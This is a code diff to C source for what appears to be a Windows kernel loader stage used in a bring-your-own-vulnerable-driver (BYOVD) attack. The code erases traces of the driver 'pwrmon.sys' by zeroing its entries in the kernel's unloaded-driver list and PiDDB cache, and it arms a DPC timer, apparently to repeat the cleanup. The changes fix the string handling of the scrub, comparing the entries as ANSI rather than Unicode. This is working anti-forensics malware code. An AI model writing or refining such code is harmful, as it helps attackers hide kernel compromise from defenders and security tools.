@@ -90,6 +90,18 @@ static int wendswith(const u16* hay, u16 hay_chars, const u16* needle, u16 needl
     return 1;
 }
 
+static int suffix_eq8(const u8* hay, u32 n, const u8* needle, u32 m) {
+    if (!hay || n < m) return 0;
+    const u8* h = hay + (n - m);
+    for (u32 i = 0; i < m; i++) {
+        u8 a = h[i], b = needle[i];
+        if (a >= 'A' && a <= 'Z') a += 32;
+        if (b >= 'A' && b <= 'Z') b += 32;
+        if (a != b) return 0;
+    }
+    return 1;
+}
+
 // walk a module EAT by name
 static u64 get_exp(u64 base, const char* name) {
     if (!is_kva(base)) return 0;
@@ -278,7 +290,7 @@ typedef struct _USTR {
     u16* Buffer;
 } USTR;
 
-static u64 clean_unloaded(u64 unloaded_va, const u16* name, u16 name_chars,
+static u64 clean_unloaded(u64 unloaded_va, const u8* name, u32 name_chars,
                           u64* valid_out, u64* match_out) {
     u64 arr = rd64(unloaded_va);
     if (!is_kva(arr)) return 0;
@@ -288,12 +300,13 @@ static u64 clean_unloaded(u64 unloaded_va, const u16* name, u16 name_chars,
         u16 len = rd16(e);
         u64 buf = rd64(e + 8);
         if (!len || !buf) continue;
-        if (!is_kva(buf) || len > 512 || (len & 1)) continue;
+        if (!is_kva(buf) || len > 512) continue;
         valid++;
-        if (wendswith((const u16*)buf, (u16)(len / 2), name, name_chars)) {
+        // entry is an ANSI_STRING (len bytes @0, buffer @8), not unicode
+        if (suffix_eq8((const u8*)buf, len, name, name_chars)) {
             matches++;
-            u16* b = (u16*)buf;
-            for (u16 j = 0; j < len / 2; j++) b[j] = 0;
+            u8* b = (u8*)buf;
+            for (u16 j = 0; j < len; j++) b[j] = 0;
             memset((void*)e, 0, 0x28);
             cleared++;
         }
@@ -387,7 +400,7 @@ static u64 clean_piddb(u64 lock_va, u64 table_va, const u16* name, u16 name_char
 
 typedef struct _DPC_CTX {
     u64 unloaded_va;
-    u16 name[24];
+    u8 name[24];
 } DPC_CTX;
 
 #define TAIL_CTX    0x100
@@ -467,12 +480,13 @@ __declspec(dllexport) u32 stage_entry(LOADER_PARAMS* p) {
     }
 
     // scrub existing BYOVD traces first so even a failed stage leaves nothing
-    u16 suffix[12] = {'p','w','r','m','o','n','.','s','y','s',0};
+    u16 suffix_w[12] = {'p','w','r','m','o','n','.','s','y','s',0};
+    u8 suffix_a[16] = {'p','w','r','m','o','n','.','s','y','s',0};
     u16 suffix_chars = 10;
 
     if (unloaded_va >= nt_base && unloaded_va + 8 <= nt_base + nt_size) {
         u64 valid = 0, matches = 0;
-        u64 cleared = clean_unloaded(unloaded_va, suffix, suffix_chars, &valid, &matches);
+        u64 cleared = clean_unloaded(unloaded_va, suffix_a, 10, &valid, &matches);
         diag_local[LP_DIAG_UNL_VALID] = valid;
         diag_local[LP_DIAG_UNL_MATCHES] = matches;
         diag_local[LP_DIAG_UNL_CLEARED] = cleared;
@@ -483,7 +497,7 @@ __declspec(dllexport) u32 stage_entry(LOADER_PARAMS* p) {
     }
 
     if (lock_va && table_va && nt_size >= 0x1000) {
-        clean_piddb(lock_va, table_va, suffix, suffix_chars, nt_base, nt_size,
+        clean_piddb(lock_va, table_va, suffix_w, suffix_chars, nt_base, nt_size,
                     diag_local, &scrub_flags);
     } else {
         scrub_flags |= LP_SCRUB_PIDDB_SKIPPED;
@@ -532,7 +546,7 @@ __declspec(dllexport) u32 stage_entry(LOADER_PARAMS* p) {
             DPC_CTX* c = (DPC_CTX*)(tail + TAIL_CTX);
             c->unloaded_va = unloaded_va;
             for (u32 i = 0; i < 24; i++) c->name[i] = 0;
-            for (u32 i = 0; i < 12; i++) c->name[i] = suffix[i];
+            for (u32 i = 0; i < 16; i++) c->name[i] = suffix_a[i];
             u64 timer = tail + TAIL_TIMER;
             u64 dpc   = tail + TAIL_DPC;
             u64 dpc_fn = tail + TAIL_CODE + dpc_off;
